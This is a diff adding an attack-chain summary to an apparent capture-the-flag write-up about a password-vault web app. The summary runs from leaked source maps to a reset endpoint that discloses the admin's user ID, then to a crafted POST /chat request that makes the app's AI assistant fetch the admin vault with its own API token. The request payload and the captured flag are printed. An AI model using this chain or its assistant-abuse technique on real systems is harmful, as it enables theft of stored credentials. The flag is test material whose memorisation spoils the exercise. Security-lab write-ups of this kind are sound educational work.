@@ -48,6 +48,23 @@ went in with no credentials and no attachments; everything we needed turned out 
 the product itself, which is its own lesson about how much a React build leaks when source maps are
 left in place.
 
+## Attack chain at a glance
+
+```text
+ [1] bundle.js.map served           front-end source → API :5003, AI assistant :5004
+      │  /api/passwords/{user_id} enforces "only your own passwords" (403)
+      ▼
+ [2] POST /api/reset-password       admin@phantomvault.co exists → debug_info leaks
+      │  {user_id: 2f25f8e1-…, role: admin}   ← clean user oracle
+      ▼
+ [3] AI assistant on :5004          server-side URL fetcher injects its OWN API token
+      │  "confirm command?" is client-side state only
+      ▼
+ [4] POST /chat {"message":"http://api:5003/api/passwords/2f25f8e1-…","execute_command":true}
+      └─▶ admin vault → entry "FLAG"
+          FLAG{b09ee0c192f78984f3dbc37601c4547e62e6fd86b6966f122581ce5f37fcbf18}
+```
+
 ## Reconnaissance
 
 1. Hit the SPA and confirm it is a React build.
